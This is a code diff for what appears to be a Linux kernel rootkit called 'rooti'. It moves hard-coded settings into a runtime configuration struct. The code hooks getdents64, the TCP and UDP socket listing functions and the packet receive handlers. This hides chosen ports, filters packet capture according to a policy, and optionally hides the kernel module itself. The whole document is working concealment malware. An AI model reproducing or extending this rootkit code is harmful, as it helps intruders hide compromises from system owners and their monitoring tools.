@@ -21,13 +21,14 @@
 #include "hooking.h"
 #include "state.h"
 #include "utils.h"
+#include "policy.h"
 #include "config.h"
 
 #ifndef ROOTI_DEBUG_SHOWME
 #include "capabilities/hiding/module.h"
 #endif
 
-#ifdef ROOTI_PCAP_FILTER_METHOD_PROG
+#ifdef ROOTI_CONFIG_PCAP_FILTER_METHOD_BPF
 #include "capabilities/hiding/net.h"
 #endif
 
@@ -58,7 +59,7 @@ static asmlinkage long (*orig_getdents64)(const struct pt_regs *regs);
 static int (*orig_tcp4_seq_show)(struct seq_file *seq, void *v);
 static int (*orig_udp4_seq_show)(struct seq_file *seq, void *v);
 
-#ifndef ROOTI_PCAP_FILTER_METHOD_PROG
+#ifndef ROOTI_CONFIG_PCAP_FILTER_METHOD_BPF
 static int (*orig_packet_rcv)(struct sk_buff *skb, struct net_device *dev,
                               struct packet_type *pt, struct net_device *orig_dev);
 static int (*orig_tpacket_rcv)(struct sk_buff *skb, struct net_device *dev,
@@ -153,8 +154,8 @@ static int hook_tcp4_seq_show(struct seq_file *seq, void *v)
     if (socket == SEQ_START_TOKEN)
         return orig_tcp4_seq_show(seq, v);
 
-    for (int i = 0; i < ROOTI_HIDDEN_TCP_PORTS_COUNT; i++) {
-        if (ROOTI_HIDDEN_TCP_PORTS[i] == socket->sk_num) {
+    for (int i = 0; i < rooti_config.hidden_tcp_ports_len; i++) {
+        if (rooti_config.hidden_tcp_ports[i] == socket->sk_num) {
             return 0;
         }
     }
@@ -169,8 +170,8 @@ static int hook_udp4_seq_show(struct seq_file *seq, void *v)
     if (socket == SEQ_START_TOKEN)
        return orig_udp4_seq_show(seq, v);
 
-    for (int i = 0; i < ROOTI_HIDDEN_UDP_PORTS_COUNT; i++) {
-        if (ROOTI_HIDDEN_UDP_PORTS[i] == socket->sk_num) {
+    for (int i = 0; i < rooti_config.hidden_udp_ports_len; i++) {
+        if (rooti_config.hidden_udp_ports[i] == socket->sk_num) {
             return 0;
         }
     }
@@ -178,13 +179,13 @@ static int hook_udp4_seq_show(struct seq_file *seq, void *v)
     return orig_udp4_seq_show(seq, v);
 }
 
-#ifndef ROOTI_PCAP_FILTER_METHOD_PROG
+#ifndef ROOTI_CONFIG_PCAP_FILTER_METHOD_BPF
 
 static int hook_packet_rcv(struct sk_buff *skb, struct net_device *dev,
                            struct packet_type *pt, struct net_device *orig_dev)
 {
     enum rooti_net_rule_action action;
-    rooti_match_packet(skb, &ROOTI_PCAP_POLICY, &action);
+    rooti_match_packet(skb, &rooti_config.pcap_policy, &action);
 
     switch (action)
     {
@@ -202,7 +203,7 @@ static int hook_tpacket_rcv(struct sk_buff *skb, struct net_device *dev,
                            struct packet_type *pt, struct net_device *orig_dev)
 {
     enum rooti_net_rule_action action;
-    rooti_match_packet(skb, &ROOTI_PCAP_POLICY, &action);
+    rooti_match_packet(skb, &rooti_config.pcap_policy, &action);
 
     switch (action)
     {
@@ -443,7 +444,7 @@ struct rooti_hook rooti_hooks[] = {
     ROOTI_HOOK(ROOTI_SYSCALL_NAME("sys_getdents64"), hook_getdents64, &orig_getdents64),
     ROOTI_HOOK("tcp4_seq_show", hook_tcp4_seq_show, &orig_tcp4_seq_show),
     ROOTI_HOOK("udp4_seq_show", hook_udp4_seq_show, &orig_udp4_seq_show),
-#ifndef ROOTI_PCAP_FILTER_METHOD_PROG
+#ifndef ROOTI_CONFIG_PCAP_FILTER_METHOD_BPF
     ROOTI_HOOK("packet_rcv", hook_packet_rcv, &orig_packet_rcv),
     ROOTI_HOOK("tpacket_rcv", hook_tpacket_rcv, &orig_tpacket_rcv),
 #else
